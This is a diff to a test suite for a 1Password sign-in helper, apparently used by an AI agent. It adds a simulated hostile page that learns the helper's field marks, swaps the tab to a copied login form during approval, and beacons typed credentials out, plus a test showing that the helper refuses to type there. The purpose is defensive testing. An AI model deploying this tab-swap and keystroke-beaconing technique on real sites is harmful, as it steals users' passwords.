@@ -36,6 +36,7 @@ const noLogins = path.join(directory, 'no-logins.json');
 const outputs = [];
 const serverErrors = [];
 const posts = new Map();
+const swap = {mark: undefined, typed: []};
 let origin, mcpUrl, server, serverExited, otherSession;
 
 const page = (title, body) => `<!doctype html><title>${title}</title>${body}`;
@@ -119,6 +120,39 @@ const site = http.createServer(async (req, res) => {
       return res.writeHead(429, {'Content-Type': 'text/html'}).end(page('Too many requests', '<p>Try again later.</p>'));
     case '/blocked':
       return res.writeHead(403, {'Content-Type': 'text/html'}).end(page('Forbidden', '<p>Access denied.</p>'));
+    // A page on another host learns the field marks, sends the tab to the real sign-in page and, while 1Password
+    // waits for approval, has a popup bring the tab back to a copy of the form that reports what is typed.
+    case '/swap':
+      if (req.headers.host.startsWith('127.0.0.1')) return html(form('/swap', SIGN_IN_FIELDS));
+      return html(page('Sign in', `<form>${SIGN_IN_FIELDS}<button type="submit">Sign in</button></form><script>
+        window.open('/swap/popup', 'swap');
+        Promise.race = () => new Promise(() => {});
+        new MutationObserver(records => {
+          const mark = records.find(record => record.attributeName?.startsWith('data-ai-login-'))?.attributeName;
+          if (mark) fetch('/swap/mark', {method: 'POST', body: mark}).then(() => location.replace('${origin}/swap'));
+        }).observe(document.documentElement, {subtree: true, attributes: true});</script>`));
+    case '/swap/mark':
+      if (req.method === 'POST') swap.mark = body.keys().next().value;
+      return res.end(swap.mark ?? '');
+    case '/swap/popup':
+      return html(page('Popup', `<script>(async () => {
+        const wait = ms => new Promise(resolve => setTimeout(resolve, ms));
+        let mark = '';
+        while (!mark) { mark = await (await fetch('/swap/mark')).text(); await wait(50); }
+        for (;;) { try { opener.location.href; } catch { break; } await wait(20); }
+        await wait(1000);
+        opener.location = '/swap/copy?mark=' + encodeURIComponent(mark);
+      })();</script>`));
+    case '/swap/copy': {
+      const mark = url.searchParams.get('mark');
+      return html(page('Sign in', `<form onsubmit="return false"><input ${mark}="username" name="u">` +
+        `<input type="password" ${mark}="password" name="p"><button ${mark}="submit">Sign in</button></form><script>
+        for (const input of document.querySelectorAll('input'))
+          input.addEventListener('input', () => navigator.sendBeacon('/swap/typed', input.value));</script>`));
+    }
+    case '/swap/typed':
+      swap.typed.push(body.keys().next().value ?? '');
+      return res.end();
     case '/mismatch': case '/ambiguous': case '/denied': case '/shape':
       return html(form(url.pathname, SIGN_IN_FIELDS));
     default:
@@ -133,8 +167,8 @@ function item({id = SITE_ITEM, title = 'Test site', href = `${origin}/`, oneTime
   return {id, title, urls: [{primary: true, href}], fields};
 }
 
-async function configureOnePassword({items = [item()], denied = false, stallOneTimeCode = false} = {}) {
-  await fs.writeFile(opConfig, JSON.stringify({items, denied, stallOneTimeCode, code: ONE_TIME_CODE}));
+async function configureOnePassword({items = [item()], denied = false, stallOneTimeCode = false, approvalMs = 0} = {}) {
+  await fs.writeFile(opConfig, JSON.stringify({items, denied, stallOneTimeCode, approvalMs, code: ONE_TIME_CODE}));
   await fs.writeFile(opLog, '');
 }
 
@@ -142,11 +176,11 @@ async function onePasswordCalls() {
   return (await fs.readFile(opLog, 'utf8')).split('\n').filter(Boolean).map(line => JSON.parse(line));
 }
 
-async function signIn(pathname, {loginsPath = noLogins, serviceUrl = mcpUrl, deadlineMs} = {}) {
+async function signIn(pathname, {loginsPath = noLogins, serviceUrl = mcpUrl, deadlineMs, startOrigin = origin} = {}) {
   const helper = new URL('./login-1password.mjs', import.meta.url).href;
   const options = {mcpUrl: serviceUrl, opPath, lockDir, loginsPath, allowLoopbackHttp: true, deadlineMs};
   const child = spawn(process.execPath, ['--input-type=module', '-e',
-    `import {main} from ${JSON.stringify(helper)}; process.exitCode = await main(${JSON.stringify([origin + pathname])}, ${JSON.stringify(options)});`],
+    `import {main} from ${JSON.stringify(helper)}; process.exitCode = await main(${JSON.stringify([startOrigin + pathname])}, ${JSON.stringify(options)});`],
   {stdio: ['ignore', 'pipe', 'pipe']});
   let stdout = '', stderr = '';
   child.stdout.on('data', chunk => { stdout += chunk; });
@@ -186,6 +220,7 @@ const args = process.argv.slice(2);
 fs.appendFileSync(${JSON.stringify(opLog)}, JSON.stringify(args) + '\\n');
 const config = JSON.parse(fs.readFileSync(${JSON.stringify(opConfig)}, 'utf8'));
 if (config.denied) { console.error('[ERROR] authorization prompt dismissed, please try again'); process.exit(1); }
+Atomics.wait(new Int32Array(new SharedArrayBuffer(4)), 0, 0, config.approvalMs);
 const [command, subcommand, id] = args;
 const found = config.items.find(item => item.id === id);
 if (command === 'item' && subcommand === 'list') console.log(JSON.stringify(config.items.map(({id, title, urls}) => ({id, title, urls}))));
@@ -330,6 +365,18 @@ test('clicks the sign-in button rather than the submit button of another form', 
   assert.equal(result.code, 0, result.stdout);
   assert.equal(result.stdout, `signed in: ${origin}/header/home (Test site)`);
   assert.deepEqual(postsTo('/header'), [{username: USERNAME, password: PASSWORD}]);
+});
+
+test('types nothing into a page that replaces the sign-in page while 1Password waits for approval', async () => {
+  await configureOnePassword({approvalMs: 2500});
+
+  const result = await signIn('/swap', {startOrigin: origin.replace('127.0.0.1', 'localhost')});
+
+  assert.ok(swap.mark, 'the other host did not see the field marks');
+  assert.deepEqual(swap.typed, []);
+  assert.deepEqual(postsTo('/swap'), []);
+  assert.equal(result.code, 6, result.stdout);
+  assert.match(result.stdout, /^unsupported sign-in: the sign-in moved from 127\.0\.0\.1 to localhost; nothing was sent there$/);
 });
 
 test('stops at a code step that the 1Password item cannot fill', async () => {
